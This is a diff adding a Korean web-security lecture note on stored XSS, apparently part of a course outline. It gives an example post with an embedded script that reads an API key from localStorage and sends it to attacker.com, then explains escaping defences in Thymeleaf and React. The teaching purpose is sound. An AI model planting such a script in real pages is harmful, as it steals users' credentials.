@@ -358,3 +358,19 @@
   ```
 - 확인: 크롬 개발자 도구 → Application 탭 → Local Storage
 - 다음 강의 예고: 로컬 스토리지는 자바스크립트로 누구나 읽을 수 있다 → XSS 로 열쇠를 훔칠 수 있다
+
+## 42강 - XSS 공격
+- 핵심: XSS = 남이 쓴 글 속에 숨긴 스크립트가, 그 글을 보는 다른 사람의 브라우저에서 실행되는 공격 (코드 변경 없음)
+- 왜 위험한가: 41강처럼 열쇠를 로컬 스토리지에 두면, 숨겨진 스크립트가 열쇠를 꺼내 해커 서버로 보낼 수 있다.
+  ```html
+  안녕하세요. 이번 겨울 너무 좋네요!! ^ ^
+  <script>
+    const apiKey = localStorage.getItem('apiKey');
+    if (apiKey) new Image().src = `https://attacker.com/steal?apiKey=${apiKey}`;
+  </script>
+  ```
+- 막는 방법: 글 내용을 "글자 그대로" 보여주기 (HTML 이스케이프 → `<script>` 가 실행되지 않고 글자로 보임)
+  - 타임리프 `th:text`, `[[...]]` / 리액트 `{content}` → 기본으로 막아 줌
+  - 타임리프 `th:utext`, `[(...)]` / 리액트 `dangerouslySetInnerHTML` → 막지 않음 (HTML 그대로 실행)
+- 그런데 게시글 본문은 굵게/색상 등 꾸미기 때문에 일부러 HTML 을 허용하는 경우가 많다 → 그만큼 위험
+- 필터링을 해도 허점이 있을 수 있다 → "XSS 는 언젠가 뚫릴 수 있다" 고 보고, 뚫려도 열쇠는 못 훔치게 하는 게 2부의 목표
